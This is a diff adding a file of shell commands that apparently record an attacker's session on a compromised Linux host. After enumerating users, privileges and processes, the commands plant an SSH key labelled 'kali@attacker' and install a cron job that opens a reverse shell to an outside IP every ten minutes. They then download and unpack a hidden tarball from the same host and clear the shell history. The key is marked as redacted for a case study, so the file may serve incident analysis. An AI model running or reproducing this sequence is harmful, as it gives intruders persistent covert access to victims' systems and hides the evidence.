@@ -1,0 +1,21 @@
+ls -la
+cat /etc/passwd
+id
+uname -a
+cat /etc/os-release
+sudo -l
+w
+ps aux | head -50
+cat ~/.ssh/authorized_keys
+mkdir -p ~/.ssh
+echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC7x7Tq2Lm9vP0bN4cZ8kR1dF6gH3jS5wE2aY9uI0oQ7eMREDACTEDFORCASESTUDY== kali@attacker' >> ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys
+crontab -l
+(crontab -l 2>/dev/null; echo '*/10 * * * * /bin/bash -c "bash -i >& /dev/tcp/203.0.113.57/4444 0>&1"') | crontab -
+crontab -l
+curl -s http://203.0.113.57:8000/x86_64.tar.gz -o /tmp/.x.tar.gz
+cd /tmp && tar xzf .x.tar.gz
+ls -la /tmp
+rm /tmp/.x.tar.gz
+history -c
+exit
